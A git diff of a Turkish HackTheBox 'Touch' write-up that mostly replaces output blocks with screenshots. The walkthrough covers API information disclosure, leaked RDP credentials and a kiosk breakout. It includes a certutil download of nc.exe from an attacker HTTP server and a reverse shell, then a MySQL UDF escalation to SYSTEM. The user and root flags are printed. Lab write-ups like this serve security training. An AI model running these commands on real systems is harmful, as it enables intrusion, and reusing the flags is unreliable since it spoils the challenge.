@@ -1,10 +1,4 @@
-# HackTheBox - Touch
-
-**Zorluk:** Medium/Hard (Windows)
-**Tarih:** 30 Kasım 2026
-**Yazar:** [kendi nickini buraya yaz]
-
----
+# Touch
 
 ## Özet
 
@@ -12,7 +6,7 @@ Touch makinesi, bir "Nexion DeviceHub" kiosk cihazının web paneli üzerinden b
 
 ---
 
-## 1. Keşif (Nmap)
+## 1. Keşif 
 
 İlk adım her zaman olduğu gibi tam port taraması:
 
@@ -20,20 +14,10 @@ Touch makinesi, bir "Nexion DeviceHub" kiosk cihazının web paneli üzerinden b
 nmap -sC -sV -p- -min-rate 5000 -T4 10.129.158.248 -oN nmap.txt
 ```
 
-**Çıktı:**
-```
-PORT     STATE SERVICE       VERSION
-135/tcp  open  msrpc         Microsoft Windows RPC
-3389/tcp open  ms-wbt-server Microsoft Terminal Service
-5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
-|_http-title: Not Found
-8443/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
-| http-title: Nexion DeviceHub - Login
-|_Requested resource was /login
-Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
-```
+<img width="769" height="446" alt="nmap" src="https://github.com/user-attachments/assets/85eb7386-986e-48fb-94dc-5110eb8d0267" />
 
-**Değerlendirme:** Klasik Windows portları (135 - RPC, 3389 - RDP) yanında, 8443 portunda özel bir web uygulaması (Nexion DeviceHub) çalışıyor. İlk giriş noktası burası olacak, çünkü RDP'ye zaten geçerli bir credential olmadan bağlanamayız.
+
+Klasik Windows portları (135 - RPC, 3389 - RDP) yanında, 8443 portunda özel bir web uygulaması (Nexion DeviceHub) çalışıyor. İlk giriş noktası burası olacak, çünkü RDP'ye zaten geçerli bir credential olmadan bağlanamayız.
 
 ---
 
@@ -59,31 +43,29 @@ Panelin altında gizli endpoint'ler olup olmadığını anlamak için dizin fuzz
 ffuf -u http://10.129.158.248:8443/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt -fw 1
 ```
 
+<img width="941" height="517" alt="ffuf1" src="https://github.com/user-attachments/assets/fcdd7348-a8a2-4fb0-a1f6-7c9bb2f9c68d" />
+
 Bu tarama `/api` dizinini ortaya çıkardı. Aynı mantıkla bir seviye daha derine indim:
 
 ```bash
 ffuf -u http://10.129.158.248:8443/api/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt -fw 1
 ```
 
+<img width="973" height="502" alt="ffuf2" src="https://github.com/user-attachments/assets/3ddfae84-be3c-4dfd-b456-b2c4108d525c" />
+
 `/api/status` endpoint'i 200 döndü. İçeriği:
 
-```json
-{
-  "device": "Nexion DeviceHub DH-100",
-  "serial": "NX-DH-2024-B7042",
-  "firmware": "1.4.2",
-  "status": "online",
-  "uptime": 4474
-}
-```
+<img width="559" height="226" alt="apistatus" src="https://github.com/user-attachments/assets/abc69865-0ff4-4ecd-a7e7-051b7a3775e8" />
 
-**Neden önemli:** Bu endpoint kimlik doğrulama gerektirmeden cihaz bilgilerini (ve kritik olarak seri numarasını) sızdırıyor. Bu klasik bir **information disclosure / broken access control** zafiyeti - hassas bir alan (seri numarası = şifre) yetkisiz erişime açık bırakılmış.
+Bu endpoint kimlik doğrulama gerektirmeden cihaz bilgilerini (ve kritik olarak seri numarasını) sızdırıyor. Bu klasik bir **information disclosure / broken access control** zafiyeti - hassas bir alan (seri numarası = şifre) yetkisiz erişime açık bırakılmış.
 
 `serial` değeri olan `NX-DH-2024-B7042`'yi login formuna şifre olarak girdim ve panele giriş yapmayı başardım.
 
 ---
 
 ## 4. Dashboard - RDP Credential Keşfi
+
+<img width="974" height="791" alt="dashboard" src="https://github.com/user-attachments/assets/e5ef385b-2db8-4cfc-b9ae-9bbdf2e11751" />
 
 Panel içine girdikten sonra Dashboard sekmesinde "Show" butonuna bastığımda gizlenmiş bir credential seti ortaya çıktı:
 
@@ -92,7 +74,7 @@ Panel içine girdikten sonra Dashboard sekmesinde "Show" butonuna bastığımda 
 | Username | `KioskUser` |
 | Password | `K!0sk2026#` |
 
-**Neden önemli:** Nmap taramasında 3389 (RDP) portunun açık olduğunu zaten görmüştüm. Bu credential'lar RDP için kullanılmak üzere tasarlanmış gibi duruyor - panel bilinçli ya da bilinçsiz olarak RDP erişim bilgisini sızdırıyor.
+Nmap taramasında 3389 (RDP) portunun açık olduğunu zaten görmüştüm. Bu credential'lar RDP için kullanılmak üzere tasarlanmış gibi duruyor - panel bilinçli ya da bilinçsiz olarak RDP erişim bilgisini sızdırıyor.
 
 ---
 
@@ -103,22 +85,36 @@ Bulduğum credential'larla RDP bağlantısı kurdum:
 ```bash
 xfreerdp /v:10.129.158.248 /u:KioskUser /sec:rdp /cert:ignore
 ```
+<img width="1176" height="367" alt="rdp" src="https://github.com/user-attachments/assets/7c8b7e98-d6ca-48b3-b910-120af67ea6da" />
 
 Bağlantı kurulduğunda karşıma doğrudan bir **kiosk uygulaması** çıktı (masaüstüne değil, kısıtlı bir uygulamaya düşüyorum). Uygulama bir "staff girişi" ekranı sunuyor, dil seçimi yaptırıyor ve ardından panelden aldığım credential'ları giriş olarak istiyor.
 
+<img width="1276" height="828" alt="staff1" src="https://github.com/user-attachments/assets/492f0fa1-0caa-4493-b7d7-a7edebc55684" />
+
+<img width="1278" height="795" alt="staff2" src="https://github.com/user-attachments/assets/8d7c17ec-9103-4640-bcdf-52910a0d6236" />
+
+<img width="1275" height="832" alt="staff3" src="https://github.com/user-attachments/assets/64880dbc-bd5b-4587-abae-7da6e93c6c74" />
+
 Giriş yaptıktan sonra Dashboard'da işlem loglarının düştüğünü gördüm; uygulama bir pasaport/belge tarama adımına geçiyor (muhtemelen bir donanım tarayıcıyı simüle ediyor).
 
+<img width="1274" height="773" alt="error" src="https://github.com/user-attachments/assets/dc07b4da-d02a-41a6-a57b-363927cd50c4" />
+
 **Bypass mantığı:** Tarama adımı tam olarak başlarken dashboard üzerinden "poweroff" (tarayıcıyı kapat) komutunu tetikledim. Tarayıcı kapalıyken tekrar tarama başlattığımda, uygulama beklenen donanım yanıtını alamadığı için bir **hata ekranına** düşüyor ve bu hata ekranı bana bir link sunuyor. Bu, klasik bir **error-state / race condition** zafiyeti: uygulama, beklenmedik bir donanım hatasını güvenli şekilde ele almıyor ve kısıtlı kiosk modundan çıkan bir pencere açıyor.
+
+<img width="961" height="792" alt="poweroff" src="https://github.com/user-attachments/assets/15d8ca9a-a888-4875-b896-81cb18001e30" />
+
+<img width="1277" height="799" alt="link" src="https://github.com/user-attachments/assets/4448b941-25f6-4454-b27b-bf0e46094789" />
 
 Açılan hata linkinin adres çubuğuna şunu yazdım:
 
 ```
 C://Windows//System32//Cmd.exe
 ```
+<img width="1276" height="325" alt="cmdindi" src="https://github.com/user-attachments/assets/1c6513b4-f55a-450f-9bda-b830fcb4d1e3" />
 
 Uygulama bunu bir dosya indirme isteği gibi işleyip `cmd.exe`'yi indirmeme izin verdi. İndirdiğim `cmd.exe`'yi çalıştırdığımda, kiosk modunun dışında, tam yetkili (KioskUser bağlamında) bir komut istemi elde ettim.
 
-**Neden işe yaradı:** Kiosk tarayıcısı/uygulaması, kullanıcı girdisini (adres çubuğu) yeterince doğrulamadan dosya sistemi yoluna izin veriyor - bu bir **path traversal / arbitrary file access** zafiyeti, ve kiosk modundan kaçışın (kiosk breakout) klasik bir örneği.
+Kiosk tarayıcısı/uygulaması, kullanıcı girdisini (adres çubuğu) yeterince doğrulamadan dosya sistemi yoluna izin veriyor - bu bir **path traversal / arbitrary file access** zafiyeti, ve kiosk modundan kaçışın (kiosk breakout) klasik bir örneği.
 
 ---
 
@@ -126,9 +122,7 @@ Uygulama bunu bir dosya indirme isteği gibi işleyip `cmd.exe`'yi indirmeme izi
 
 `cmd.exe` üzerinden masaüstüne giderek user flag'i okudum:
 
-```
-96c15b11cf2291c3488c7217bea75b37
-```
+<img width="849" height="281" alt="usertxt" src="https://github.com/user-attachments/assets/a74b842e-45a6-42e8-b8a9-38a3095622b5" />
 
 ---
 
@@ -143,6 +137,9 @@ Elimdeki cmd.exe erişimi kararsız olduğu için (kiosk uygulaması arka planda
 python3 -m http.server 8000
 ```
 
+<img width="1132" height="326" alt="serveraçtık" src="https://github.com/user-attachments/assets/ff0e5878-028b-41da-9c22-ef3304b9b90c" />
+
+
 **Hedefte - nc.exe'yi indirip (certutil ile, native bir Windows LOLBin kullanarak) doğrudan reverse shell olarak tetikledim:**
 ```cmd
 certutil -urlcache -split -f http://10.10.14.76:8000/nc.exe C:\Temp\nc.exe
@@ -156,15 +153,8 @@ rlwrap nc -nvlp 1234
 
 Bağlantı geldi ve stabil bir shell elde ettim:
 
-```
-listening on [any] 1234 ...
-connect to [10.10.14.76] from (UNKNOWN) [10.129.158.248] 61570
-Microsoft Windows [Version 10.0.26100.9457]
+<img width="527" height="345" alt="shellaldık" src="https://github.com/user-attachments/assets/dad2fc7b-5ee5-4f1f-9c09-3ffa92527a9e" />
 
-C:\Temp>
-```
-
----
 
 ## 8. Post-Exploitation - Kaynak Kod İncelemesi
 
@@ -182,17 +172,12 @@ type index.ts
 
 ve şu satırı buldum:
 
-```ts
-const defaults = {
-  host: "127.0.0.1",
-  port: 3306,
-  user: "kiosk_app",
-  password: "K!0sk_R3pl1ca#DB",
-  database: "htb_airways"
-};
-```
+<img width="1030" height="298" alt="database" src="https://github.com/user-attachments/assets/50801ae8-c000-48ee-ac2e-af3d62a1a403" />
 
-**Neden önemli:** Bu, uygulamanın veritabanı bağlantı bilgilerini (**hardcoded credentials**) içeren klasik bir güvenlik hatası. Kaynak kodun dosya sisteminde düz metin olarak erişilebilir bırakılması, local bir saldırgana veritabanına doğrudan erişim imkânı veriyor.
+<img width="957" height="579" alt="mysqlvar" src="https://github.com/user-attachments/assets/3c9e9861-6cd4-44f3-8693-bf867a60be6b" />
+
+
+Bu, uygulamanın veritabanı bağlantı bilgilerini (**hardcoded credentials**) içeren klasik bir güvenlik hatası. Kaynak kodun dosya sisteminde düz metin olarak erişilebilir bırakılması, local bir saldırgana veritabanına doğrudan erişim imkânı veriyor.
 
 Bu bilgiyle beraber, nmap taramasında görmediğimiz ama `127.0.0.1:3306` üzerinde (localhost'a bağlı, dışarıya kapalı) bir MySQL servisinin çalıştığını öğrenmiş oldum.
 
@@ -208,13 +193,8 @@ MySQL client'ı `C:\MySQL\bin` dizininde buldum ve bulduğum credential ile bağ
 mysql.exe -u kiosk_app -pK!0sk_R3pl1ca#DB -h 127.0.0.1 -P 3306 -e "SHOW DATABASES;"
 ```
 
-**Çıktı:**
-```
-Database
-htb_airways
-information_schema
-performance_schema
-```
+<img width="776" height="129" alt="mysql1" src="https://github.com/user-attachments/assets/f67c47b6-85a9-4491-ad69-11cb5ec61853" />
+
 
 `htb_airways` veritabanı ilgi çekici, tablolarına baktım:
 
@@ -283,7 +263,7 @@ type "C:\ProgramData\HTB Airways\refresh-dates.bat"
 C:\MySQL\bin\mysql.exe -u root -pHTB@irw4ys_DB!2026 < "C:\ProgramData\HTB Airways\refresh-dates.sql" 2>nul
 ```
 
-**Neden önemli:** Bu, otomatik bakım/senkronizasyon script'lerinde **plaintext credential saklamanın** klasik bir örneği. MySQL root şifresi: `HTB@irw4ys_DB!2026`
+Bu, otomatik bakım/senkronizasyon script'lerinde **plaintext credential saklamanın** klasik bir örneği. MySQL root şifresi: `HTB@irw4ys_DB!2026`
 
 ---
 
@@ -368,19 +348,8 @@ sys_eval('type C:\\Users\\Administrator\\Desktop\\root.txt')
 37ecb57e8e7aa2efa0a599ea0dc6e90f
 ```
 
----
+<img width="1088" height="97" alt="roottxt" src="https://github.com/user-attachments/assets/c1cabf43-71a5-417b-9403-51835bbe206c" />
 
-## Özet Tablo
-
-| Aşama | Zafiyet / Teknik | Sonuç |
-|---|---|---|
-| Recon | Nmap full port scan | 135, 3389, 5985, 8443 açık portlar |
-| Web | Kaynak kodda ipucu + API information disclosure | Login şifresi (seri no) bulundu |
-| Auth | Panel içi credential sızıntısı | RDP credential'ları ele geçirildi |
-| Kiosk Breakout | Hata durumu + adres çubuğu path injection | `cmd.exe` erişimi, user flag |
-| Lateral Info | Hardcoded credentials (kaynak kod) | MySQL `kiosk_app` erişimi |
-| Priv Esc Prep | Plaintext credential (scheduled script) | MySQL `root` şifresi |
-| Priv Esc | MySQL UDF (sys_eval) injection | `NT AUTHORITY\SYSTEM`, root flag |
 
 **User Flag:** `96c15b11cf2291c3488c7217bea75b37`
 **Root Flag:** `37ecb57e8e7aa2efa0a599ea0dc6e90f`
